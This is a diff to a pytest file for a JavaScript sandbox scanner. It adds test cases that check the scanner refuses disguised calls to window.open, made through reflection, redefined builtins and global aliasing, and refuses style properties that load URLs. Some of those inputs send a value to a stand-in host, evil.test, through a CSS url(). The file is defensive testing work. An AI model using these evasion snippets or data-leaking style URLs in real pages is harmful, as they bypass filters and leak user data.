@@ -264,7 +264,7 @@ RUNTIME_NAMES = [
     "window[`op${'en'}`]",
     "window[String.fromCharCode(111, 112, 101, 110)](u)",
     "const o = { k: 'open' }; window[o.k](u)",
-    "let n = 0; try {} catch (n) {} ; window[n]",
+    "let n = 0; try {} catch (n) { window[n] }",
     "let n = 0; n += 'x'; window[n]",
     "let n = 0; n = n + 'en'; window[n]",
     "window[typeof x === 'string' ? 'open' : 'close'](u)",
@@ -285,6 +285,133 @@ RUNTIME_NAMES = [
 @pytest.mark.parametrize("js", RUNTIME_NAMES)
 def test_a_name_built_at_run_time_is_refused(js):
     assert rules(js) & {"js-forbidden", "js-unparseable"}, js
+
+
+# --- review of the first tree-sitter version: reflection, shadowed builtins, global aliasing, style --
+
+REFLECTION = [
+    "Object.getOwnPropertyDescriptor(window, 'op' + 'en').value(u)",
+    "Object.getOwnPropertyDescriptor(window, k)",
+    "Object.getOwnPropertyDescriptors(window)",
+    "Object.getOwnPropertyNames(window)",
+    "Object.getPrototypeOf(window)",
+    "Object.entries(window).filter(e => e[0] === 'o' + 'pen')[0][1](u)",
+    "Object.values(window)",
+    "const O = Object; O.entries(window)",
+    "window.Object.entries(window)",
+    "[Object][0].entries(window)",
+    "const f = Object; f.values(window)",
+    "window.__lookupGetter__('op' + 'en')",
+    "window.__defineGetter__('x', f)",
+    "Reflect.ownKeys(window)",
+]
+
+
+@pytest.mark.parametrize("js", REFLECTION)
+def test_reading_a_global_by_reflection_is_refused(js):
+    assert rules(js) & {"js-forbidden", "js-unparseable"}, js
+
+
+SHADOWED_BUILTINS = [
+    "const Math = { floor: () => 'open' }; window[Math.floor(1)](u)",
+    "function parseInt() { return 'open'; } window[parseInt(1)](u)",
+    "let Number = () => 'open'; window[Number(1)](u)",
+    "Math = { floor: () => 'open' }; window[Math.floor(1)](u)",
+    "window.Math = { floor: () => 'open' }; window[Math.floor(1)](u)",
+    "this.Number = () => 'open'; window[Number(1)](u)",
+    "self['parseInt'] = () => 'open'; window[parseInt(1)](u)",
+    "Math.floor = () => 'open'; window[Math.floor(1)](u)",
+    "Math['floor'] = () => 'open'",
+    "Number.parseInt = () => 'open'",
+    "function f(Math) { return window[Math.floor(1)]; }",
+    "const g = function Math() { return window[Math.floor(1)]; }; g.floor = () => 'open'",
+    "(function (undefined) { window[undefined](u); })('open')",
+    "var undefined = 'open'; window[undefined](u)",
+    "const NaN = 'open'; window[NaN](u)",
+]
+
+
+@pytest.mark.parametrize("js", SHADOWED_BUILTINS)
+def test_a_redefined_builtin_cannot_be_trusted_to_return_a_number(js):
+    assert rules(js) & {"js-forbidden", "js-unparseable"}, js
+
+
+GLOBAL_ALIASING = [
+    "var n = 0; window.n = 'open'; window[n](u)",
+    "function f() { var n = 0; } window.n = 'open'; window[n](u)",
+    "n = 0; window.n = 'open'; window[n](u)",
+    "var n = 0; this.n = 'open'; window[n](u)",
+    "var n = 0; self['n'] = 'open'; window[n](u)",
+    "function n() {} window[n](u)",
+    "var items = []; for (var i = 0; i < 3; i++) { items[i]; }",
+]
+
+
+@pytest.mark.parametrize("js", GLOBAL_ALIASING)
+def test_a_global_variable_can_be_changed_through_window_so_it_is_not_trusted(js):
+    assert rules(js) & {"js-forbidden", "js-unparseable"}, js
+
+
+STYLE_THAT_LOADS_FILES = [
+    "el.style.background = 'url(https://evil.test/?c=' + v + ')'",
+    "el.style.backgroundImage = 'url(https://evil.test/x.png)'",
+    "el.style.cursor = 'url(https://evil.test/x.png), auto'",
+    "el.style.content = 'url(https://evil.test/x.png)'",
+    "el.style.filter = 'url(https://evil.test/x.svg#f)'",
+    "el.style.clipPath = 'url(https://evil.test/x.svg#c)'",
+    "el.style.maskImage = 'url(https://evil.test/x.png)'",
+    "el.style.borderImage = 'url(https://evil.test/x.png) 1'",
+    "el.style.listStyle = 'url(https://evil.test/x.png)'",
+    "el.style.shapeOutside = 'url(https://evil.test/x.png)'",
+    "el.style['background'] = u",
+    "el.style['back' + 'ground'] = u",
+    "el.style.setProperty('background', u)",
+    "el.style.setProperty('background-image', u)",
+    "el.style.setProperty('cursor', u)",
+    "el.style.setProperty(k, u)",
+    "Object.assign(el.style, { background: u })",
+    "el.style.cssText = 'background:url(https://evil.test)'",
+    "el.style = 'background:url(https://evil.test)'",
+]
+
+
+@pytest.mark.parametrize("js", STYLE_THAT_LOADS_FILES)
+def test_style_properties_that_accept_a_url_are_refused(js):
+    assert rules(js) & {"js-forbidden", "js-unparseable"}, js
+
+
+STYLE_THAT_IS_FINE = [
+    "el.style.display = 'none'; el.style.transform = 'translateX(0)'; el.style.opacity = 0.5;",
+    "el.style.maxHeight = el.scrollHeight + 'px'; el.style.backgroundColor = '#fff';",
+    "el.style.setProperty('--index', String(i)); el.style.setProperty('background-color', c);",
+    "el.style['marginTop'] = '1px'; el.style.zIndex = 3; el.style.color = 'red';",
+    "const bg = el.style.backgroundImage; const w = getComputedStyle(el).width;",
+]
+
+
+@pytest.mark.parametrize("js", STYLE_THAT_IS_FINE)
+def test_layout_and_colour_styles_are_fine(js):
+    assert scan_js(js) == [], js
+
+
+SCOPES_ARE_RESOLVED = [
+    # a parameter called n in one function does not poison a numeric n in another
+    "function a(n) { return n; } function b() { let n = 0; return items[n]; }",
+    # a global write of the same name does not touch a let/const (they are not properties of window)
+    "let n = 0; window.n = 'open'; items[n];",
+    "const k = 1; this.k = 'open'; items[k];",
+    # an IIFE's var is local
+    "(function () { var n = 0; n = n + 1; items[n]; })();",
+    # a builtin that is untouched is trusted
+    "const mid = Math.floor(items.length / 2); const x = items[mid];",
+    "const i = parseInt(el.dataset.i, 10); const y = items[i];",
+    "class K { constructor(a) { this.a = a; } at(i) { return this.a[i - 1]; } }",
+]
+
+
+@pytest.mark.parametrize("js", SCOPES_ARE_RESOLVED)
+def test_names_are_resolved_through_their_scopes(js):
+    assert scan_js(js) == [], js
 
 
 KEYS_THAT_ARE_FINE = [
